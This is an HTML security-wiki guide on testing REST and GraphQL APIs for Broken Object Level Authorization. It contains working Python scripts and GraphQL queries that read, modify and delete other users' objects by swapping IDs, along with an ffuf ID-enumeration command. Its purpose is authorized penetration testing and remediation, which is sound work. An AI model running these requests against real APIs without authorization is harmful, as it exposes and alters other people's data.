@@ -1,0 +1,441 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing API for Broken Object Level Authorization | risks.dev</title>
+<meta name="description" content="Tests REST and GraphQL APIs for Broken Object Level Authorization (BOLA/IDOR, OWASP API1:2023) by intercepting API calls, identifying object ID...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-api-for-broken-object-level-authorization">
+<meta property="og:title" content="Testing API for Broken Object Level Authorization | risks.dev">
+<meta property="og:description" content="Tests REST and GraphQL APIs for Broken Object Level Authorization (BOLA/IDOR, OWASP API1:2023) by intercepting API calls, identifying object ID...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-api-for-broken-object-level-authorization">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/api-security">API security</a></nav>
+<h1>Testing API for Broken Object Level Authorization</h1>
+<p class="lead">Tests REST and GraphQL APIs for Broken Object Level Authorization (BOLA/IDOR, OWASP API1:2023) by intercepting API calls, identifying object ID parameters (numeric IDs, UUIDs, slugs), and systematically substituting IDs belonging to other users to check whether the server enforces per-object authorization. Use when asked to test BOLA or IDOR in an API, verify object-level authorization, or assess an API for access control bypass.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Assessing REST or GraphQL APIs that use object identifiers in URL paths, query parameters, or request bodies</li>
+<li>Performing OWASP API Security Top 10 assessments where API1:2023 (BOLA) must be tested</li>
+<li>Testing multi-tenant SaaS applications where users from different tenants should not access each other&#39;s data</li>
+<li>Validating that API endpoints enforce per-object authorization checks beyond just authentication</li>
+<li>Evaluating APIs after new endpoints are added to ensure authorization middleware is applied consistently</li>
+</ul>
+<p><strong>Do not use</strong> without written authorization from the API owner. BOLA testing involves accessing or attempting to access other users&#39; data, which requires explicit permission.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Written authorization specifying the target API endpoints and scope of testing</li>
+<li>At least two test accounts with different privilege levels and distinct data sets</li>
+<li>Burp Suite Professional or OWASP ZAP configured as an intercepting proxy</li>
+<li>Authentication tokens (JWT, session cookies, API keys) for each test account</li>
+<li>API documentation (OpenAPI/Swagger spec) or access to enumerate endpoints</li>
+<li>Python 3.10+ with <code>requests</code> library for scripted testing</li>
+<li>Autorize Burp extension installed for automated BOLA detection</li>
+</ul>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-api-endpoint-discovery-and-object-id-mapping">Step 1: API Endpoint Discovery and Object ID Mapping</h3>
+<p>Enumerate all API endpoints and identify parameters that reference objects:</p>
+<p><strong>From OpenAPI/Swagger Specification:</strong></p>
+<pre tabindex="0"><code># Download and parse the OpenAPI spec
+curl -s https://target-api.example.com/api/docs/swagger.json | python3 -m json.tool
+
+# Extract all endpoints with path parameters
+curl -s https://target-api.example.com/api/docs/swagger.json | \
+  python3 -c &quot;
+import json, sys
+spec = json.load(sys.stdin)
+for path, methods in spec.get('paths', {}).items():
+    for method, details in methods.items():
+        if method in ('get','post','put','patch','delete'):
+            params = [p['name'] for p in details.get('parameters',[]) if p.get('in') in ('path','query')]
+            if params:
+                print(f'{method.upper()} {path} -&gt; params: {params}')
+&quot;</code></pre>
+<p><strong>From Burp Suite Traffic:</strong></p>
+<ol>
+<li>Browse the application as User A, exercising all features that involve data creation and retrieval</li>
+<li>In Burp, go to Target &gt; Site Map and filter for API paths (e.g., <code>/api/v1/</code>, <code>/graphql</code>)</li>
+<li>Look for patterns: <code>/api/v1/users/{id}</code>, <code>/api/v1/orders/{order_id}</code>, <code>/api/v1/documents/{doc_uuid}</code></li>
+<li>Note the object ID format: sequential integers (predictable), UUIDs (less predictable), or encoded values</li>
+</ol>
+<p><strong>Classify Object ID Types:</strong></p>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>ID Type</th>
+<th>Example</th>
+<th>Predictability</th>
+<th>BOLA Risk</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>Sequential Integer</td>
+<td><code>/orders/1042</code></td>
+<td>High - increment/decrement</td>
+<td>Critical</td>
+</tr>
+<tr>
+<td>UUID v4</td>
+<td><code>/orders/550e8400-e29b-41d4-a716-446655440000</code></td>
+<td>Low - random</td>
+<td>Medium (if leaked)</td>
+</tr>
+<tr>
+<td>Encoded/Hashed</td>
+<td><code>/orders/base64encodedvalue</code></td>
+<td>Medium - decode and predict</td>
+<td>High</td>
+</tr>
+<tr>
+<td>Composite</td>
+<td><code>/users/42/orders/1042</code></td>
+<td>High - multiple IDs to swap</td>
+<td>Critical</td>
+</tr>
+<tr>
+<td>Slug</td>
+<td><code>/profiles/john-doe</code></td>
+<td>Medium - guess usernames</td>
+<td>High</td>
+</tr>
+</tbody></table></div>
+<h3 id="s-step-2-baseline-request-capture-with-authenticated-user">Step 2: Baseline Request Capture with Authenticated User</h3>
+<p>Capture legitimate requests for User A and User B:</p>
+<pre tabindex="0"><code>import requests
+
+BASE_URL = &quot;https://target-api.example.com/api/v1&quot;
+
+# User A credentials
+user_a_token = &quot;Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9...&quot;
+user_a_headers = {&quot;Authorization&quot;: user_a_token, &quot;Content-Type&quot;: &quot;application/json&quot;}
+
+# User B credentials
+user_b_token = &quot;Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9...&quot;
+user_b_headers = {&quot;Authorization&quot;: user_b_token, &quot;Content-Type&quot;: &quot;application/json&quot;}
+
+# Step 1: Identify User A's objects
+user_a_profile = requests.get(f&quot;{BASE_URL}/users/me&quot;, headers=user_a_headers)
+user_a_id = user_a_profile.json()[&quot;id&quot;]  # e.g., 1001
+
+user_a_orders = requests.get(f&quot;{BASE_URL}/users/{user_a_id}/orders&quot;, headers=user_a_headers)
+user_a_order_ids = [o[&quot;id&quot;] for o in user_a_orders.json()[&quot;orders&quot;]]  # e.g., [5001, 5002]
+
+# Step 2: Identify User B's objects
+user_b_profile = requests.get(f&quot;{BASE_URL}/users/me&quot;, headers=user_b_headers)
+user_b_id = user_b_profile.json()[&quot;id&quot;]  # e.g., 1002
+
+user_b_orders = requests.get(f&quot;{BASE_URL}/users/{user_b_id}/orders&quot;, headers=user_b_headers)
+user_b_order_ids = [o[&quot;id&quot;] for o in user_b_orders.json()[&quot;orders&quot;]]  # e.g., [5003, 5004]
+
+print(f&quot;User A (ID: {user_a_id}): Orders {user_a_order_ids}&quot;)
+print(f&quot;User B (ID: {user_b_id}): Orders {user_b_order_ids}&quot;)</code></pre>
+<h3 id="s-step-3-bola-testing-horizontal-privilege-escalation">Step 3: BOLA Testing - Horizontal Privilege Escalation</h3>
+<p>Attempt to access User B&#39;s objects using User A&#39;s authentication:</p>
+<pre tabindex="0"><code>import json
+
+results = []
+
+# Test 1: Access User B's profile with User A's token
+resp = requests.get(f&quot;{BASE_URL}/users/{user_b_id}&quot;, headers=user_a_headers)
+results.append({
+    &quot;test&quot;: &quot;Access other user profile&quot;,
+    &quot;endpoint&quot;: f&quot;GET /users/{user_b_id}&quot;,
+    &quot;auth&quot;: &quot;User A&quot;,
+    &quot;status&quot;: resp.status_code,
+    &quot;vulnerable&quot;: resp.status_code == 200,
+    &quot;data_leaked&quot;: list(resp.json().keys()) if resp.status_code == 200 else None
+})
+
+# Test 2: Access User B's orders with User A's token
+for order_id in user_b_order_ids:
+    resp = requests.get(f&quot;{BASE_URL}/orders/{order_id}&quot;, headers=user_a_headers)
+    results.append({
+        &quot;test&quot;: f&quot;Access other user order {order_id}&quot;,
+        &quot;endpoint&quot;: f&quot;GET /orders/{order_id}&quot;,
+        &quot;auth&quot;: &quot;User A&quot;,
+        &quot;status&quot;: resp.status_code,
+        &quot;vulnerable&quot;: resp.status_code == 200
+    })
+
+# Test 3: Modify User B's order with User A's token
+resp = requests.patch(
+    f&quot;{BASE_URL}/orders/{user_b_order_ids[0]}&quot;,
+    headers=user_a_headers,
+    json={&quot;status&quot;: &quot;cancelled&quot;}
+)
+results.append({
+    &quot;test&quot;: &quot;Modify other user order&quot;,
+    &quot;endpoint&quot;: f&quot;PATCH /orders/{user_b_order_ids[0]}&quot;,
+    &quot;auth&quot;: &quot;User A&quot;,
+    &quot;status&quot;: resp.status_code,
+    &quot;vulnerable&quot;: resp.status_code in (200, 204)
+})
+
+# Test 4: Delete User B's resource with User A's token
+resp = requests.delete(f&quot;{BASE_URL}/orders/{user_b_order_ids[0]}&quot;, headers=user_a_headers)
+results.append({
+    &quot;test&quot;: &quot;Delete other user order&quot;,
+    &quot;endpoint&quot;: f&quot;DELETE /orders/{user_b_order_ids[0]}&quot;,
+    &quot;auth&quot;: &quot;User A&quot;,
+    &quot;status&quot;: resp.status_code,
+    &quot;vulnerable&quot;: resp.status_code in (200, 204)
+})
+
+# Print results
+for r in results:
+    status = &quot;VULNERABLE&quot; if r[&quot;vulnerable&quot;] else &quot;SECURE&quot;
+    print(f&quot;[{status}] {r['test']}: {r['endpoint']} -&gt; HTTP {r['status']}&quot;)</code></pre>
+<h3 id="s-step-4-advanced-bola-techniques">Step 4: Advanced BOLA Techniques</h3>
+<p>Test for less obvious BOLA patterns:</p>
+<pre tabindex="0"><code># Technique 1: Parameter pollution - send both IDs
+resp = requests.get(
+    f&quot;{BASE_URL}/orders/{user_a_order_ids[0]}?order_id={user_b_order_ids[0]}&quot;,
+    headers=user_a_headers
+)
+print(f&quot;Parameter pollution: {resp.status_code}&quot;)
+
+# Technique 2: JSON body object ID override
+resp = requests.post(
+    f&quot;{BASE_URL}/orders/details&quot;,
+    headers=user_a_headers,
+    json={&quot;order_id&quot;: user_b_order_ids[0]}
+)
+print(f&quot;Body ID override: {resp.status_code}&quot;)
+
+# Technique 3: Array of IDs - include other user's IDs in batch request
+resp = requests.post(
+    f&quot;{BASE_URL}/orders/batch&quot;,
+    headers=user_a_headers,
+    json={&quot;order_ids&quot;: user_a_order_ids + user_b_order_ids}
+)
+print(f&quot;Batch ID inclusion: {resp.status_code}, returned {len(resp.json().get('orders',[]))} orders&quot;)
+
+# Technique 4: Numeric ID manipulation for sequential IDs
+for offset in range(-5, 6):
+    test_id = user_a_order_ids[0] + offset
+    if test_id not in user_a_order_ids:
+        resp = requests.get(f&quot;{BASE_URL}/orders/{test_id}&quot;, headers=user_a_headers)
+        if resp.status_code == 200:
+            owner = resp.json().get(&quot;user_id&quot;, &quot;unknown&quot;)
+            if str(owner) != str(user_a_id):
+                print(f&quot;BOLA: Order {test_id} belongs to user {owner}, accessible by User A&quot;)
+
+# Technique 5: Swap object ID in nested resource paths
+resp = requests.get(
+    f&quot;{BASE_URL}/users/{user_b_id}/orders/{user_b_order_ids[0]}/invoice&quot;,
+    headers=user_a_headers
+)
+print(f&quot;Nested resource BOLA: {resp.status_code}&quot;)
+
+# Technique 6: Method switching - GET may be blocked but PUT allowed
+for method in ['GET', 'PUT', 'PATCH', 'DELETE', 'HEAD', 'OPTIONS']:
+    resp = requests.request(
+        method,
+        f&quot;{BASE_URL}/users/{user_b_id}/settings&quot;,
+        headers=user_a_headers,
+        json={&quot;notifications&quot;: False} if method in ('PUT', 'PATCH') else None
+    )
+    if resp.status_code not in (401, 403, 405):
+        print(f&quot;Method {method} on other user settings: {resp.status_code}&quot;)</code></pre>
+<h3 id="s-step-5-automated-bola-detection-with-autorize-burp-suite">Step 5: Automated BOLA Detection with Autorize (Burp Suite)</h3>
+<p>Configure Autorize for automated detection:</p>
+<ol>
+<li>Install Autorize from the BApp Store in Burp Suite Professional</li>
+<li>In the Autorize tab, paste User B&#39;s authentication cookie or header</li>
+<li>Configure the interception filters:<ul>
+<li>Include: <code>.*\/api\/.*</code> (only API paths)</li>
+<li>Exclude: <code>.*\.(js|css|png|jpg)$</code> (skip static assets)</li>
+</ul>
+</li>
+<li>Set the enforcement detector:<ul>
+<li>Add conditions where response length or status code differs between User A and User B</li>
+<li>Mark as &quot;enforced&quot; if User A gets 403/401 for User B&#39;s resources</li>
+<li>Mark as &quot;bypassed&quot; if User A gets 200 with User B&#39;s data</li>
+</ul>
+</li>
+<li>Browse the application as User A; Autorize automatically replays each request with User B&#39;s token</li>
+<li>Review the Autorize results table:<ul>
+<li>Green = Authorization enforced (secure)</li>
+<li>Red = Authorization bypassed (BOLA vulnerability)</li>
+<li>Orange = Needs manual review (ambiguous response)</li>
+</ul>
+</li>
+</ol>
+<h3 id="s-step-6-graphql-bola-testing">Step 6: GraphQL BOLA Testing</h3>
+<pre tabindex="0"><code># Test BOLA in GraphQL queries using node/ID relay pattern
+# User A queries User B's order by global relay ID
+query {
+  node(id: &quot;T3JkZXI6NTAwMw==&quot;) {  # Base64 of &quot;Order:5003&quot; (User B's)
+    ... on Order {
+      id
+      totalAmount
+      shippingAddress {
+        street
+        city
+      }
+      items {
+        productName
+        quantity
+      }
+    }
+  }
+}
+
+# Test nested object access through relationships
+query {
+  user(id: &quot;1002&quot;) {  # User B's ID
+    email
+    phoneNumber
+    orders {
+      edges {
+        node {
+          id
+          totalAmount
+          paymentMethod {
+            lastFourDigits
+          }
+        }
+      }
+    }
+  }
+}</code></pre>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>BOLA</strong></td>
+<td>Broken Object Level Authorization (OWASP API1:2023) - the API does not verify that the authenticated user has permission to access the specific object referenced by the request</td>
+</tr>
+<tr>
+<td><strong>IDOR</strong></td>
+<td>Insecure Direct Object Reference - a closely related term where the application uses user-controllable input to directly access objects without authorization checks</td>
+</tr>
+<tr>
+<td><strong>Horizontal Privilege Escalation</strong></td>
+<td>Accessing resources belonging to another user at the same privilege level by manipulating object identifiers</td>
+</tr>
+<tr>
+<td><strong>Vertical Privilege Escalation</strong></td>
+<td>Accessing resources or functions restricted to a higher privilege level (e.g., regular user accessing admin endpoints)</td>
+</tr>
+<tr>
+<td><strong>Object ID Enumeration</strong></td>
+<td>Predicting valid object identifiers by analyzing their format (sequential integers, UUID patterns, encoded values)</td>
+</tr>
+<tr>
+<td><strong>Autorize</strong></td>
+<td>A Burp Suite extension that automates authorization testing by replaying requests with different user tokens</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite Professional</strong>: Intercepting proxy for capturing and manipulating API requests with Autorize extension for automated BOLA testing</li>
+<li><strong>OWASP ZAP</strong>: Open-source alternative with Access Control Testing add-on for authorization boundary testing</li>
+<li><strong>Autorize</strong>: Burp extension that automatically detects authorization enforcement by replaying requests with different user contexts</li>
+<li><strong>Postman</strong>: API testing platform for crafting and replaying requests with different authentication tokens across collections</li>
+<li><strong>ffuf</strong>: Web fuzzer that can enumerate object IDs at scale: <code>ffuf -u https://api.example.com/orders/FUZZ -w ids.txt -H &quot;Authorization: Bearer token&quot;</code></li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-e-commerce-api-bola-assessment">Scenario: E-Commerce API BOLA Assessment</h3>
+<p><strong>Context</strong>: An e-commerce platform exposes a REST API for its mobile app. The API uses sequential integer IDs for orders, users, and addresses. Two test accounts are provided: a regular customer (User A, ID 1001) and another customer (User B, ID 1002).</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Map all endpoints from the Swagger spec at <code>/api/docs</code>: identify 47 endpoints, 23 of which take object IDs</li>
+<li>Capture User A&#39;s requests for their own resources: profile, orders, addresses, payment methods, wishlist</li>
+<li>Replace User A&#39;s object IDs with User B&#39;s IDs systematically across all 23 endpoints</li>
+<li>Find that <code>GET /api/v1/orders/{id}</code> returns any order regardless of ownership (BOLA on read)</li>
+<li>Find that <code>PATCH /api/v1/addresses/{id}</code> allows modifying any user&#39;s address (BOLA on write)</li>
+<li>Find that <code>GET /api/v1/users/{id}/payment-methods</code> leaks payment card last-four digits for any user</li>
+<li>Test batch endpoint <code>POST /api/v1/orders/export</code> - accepts array of order IDs and exports all without ownership check</li>
+<li>Verify that <code>DELETE /api/v1/orders/{id}</code> correctly returns 403 for non-owned orders (authorization enforced)</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Only testing GET requests and missing BOLA in PUT/PATCH/DELETE methods that allow data modification or destruction</li>
+<li>Assuming UUIDs prevent BOLA - UUIDs are less predictable but can be leaked in API responses, logs, or URL parameters</li>
+<li>Not testing nested resource paths where authorization may be checked on the parent but not the child resource</li>
+<li>Missing BOLA in bulk/batch endpoints that accept arrays of object IDs</li>
+<li>Not considering that different API versions (v1 vs v2) may have different authorization implementations</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: Broken Object Level Authorization in Order API
+
+**ID**: API-BOLA-001
+**Severity**: High (CVSS 7.5)
+**OWASP API**: API1:2023 - Broken Object Level Authorization
+**Affected Endpoints**:
+  - GET /api/v1/orders/{id}
+  - PATCH /api/v1/addresses/{id}
+  - GET /api/v1/users/{id}/payment-methods
+  - POST /api/v1/orders/export
+
+**Description**:
+The API does not enforce object-level authorization on order retrieval,
+address modification, payment method viewing, or order export endpoints.
+An authenticated user can access or modify any other user's resources by
+substituting object IDs in the request. Sequential integer IDs make
+enumeration trivial.
+
+**Proof of Concept**:
+1. Authenticate as User A (ID 1001): POST /api/v1/auth/login
+2. Retrieve User A's order: GET /api/v1/orders/5001 -&gt; 200 OK (legitimate)
+3. Access User B's order: GET /api/v1/orders/5003 -&gt; 200 OK (BOLA - returns full order details)
+4. Modify User B's address: PATCH /api/v1/addresses/2002 -&gt; 200 OK (BOLA - address changed)
+
+**Impact**:
+- Read access to all 850,000+ customer orders including shipping addresses and order contents
+- Write access to any customer's delivery address, enabling package redirection
+- Exposure of partial payment card data for all customers
+
+**Remediation**:
+1. Implement object-level authorization middleware that verifies the authenticated user owns the requested resource
+2. Use authorization checks at the data access layer: `WHERE order.user_id = authenticated_user.id`
+3. Replace sequential integer IDs with UUIDs to reduce predictability (defense in depth, not a fix alone)
+4. Add authorization tests to the CI/CD pipeline for every endpoint that accepts object IDs
+5. Implement rate limiting per user to slow enumeration attempts</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/api-security">API security</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-api-for-broken-object-level-authorization</code></li>
+<li>MITRE ATT&amp;CK: T1190, T1059.007, T1552.001, T1027, T1070</li>
+<li>NIST CSF: PR.PS-01, ID.RA-01, PR.DS-10, DE.CM-01</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-owasp-zap">OWASP ZAP</a>, <a href="/wiki/security-tools#t-autorize">Autorize</a>, <a href="/wiki/security-tools#t-postman">Postman</a>, <a href="/wiki/security-tools#t-ffuf">ffuf</a></li>
+<li><a href="/skills/testing-api-for-broken-object-level-authorization/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/detecting-api-enumeration-attacks">Detecting API Enumeration Attacks</a></li><li><a href="/wiki/guides/exploiting-excessive-data-exposure-in-api">Exploiting Excessive Data Exposure in API</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-idor-vulnerabilities">Exploiting IDOR Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-broken-function-level-authorization">Exploiting Broken Function Level Authorization</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/testing-for-broken-access-control">Testing for Broken Access Control</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
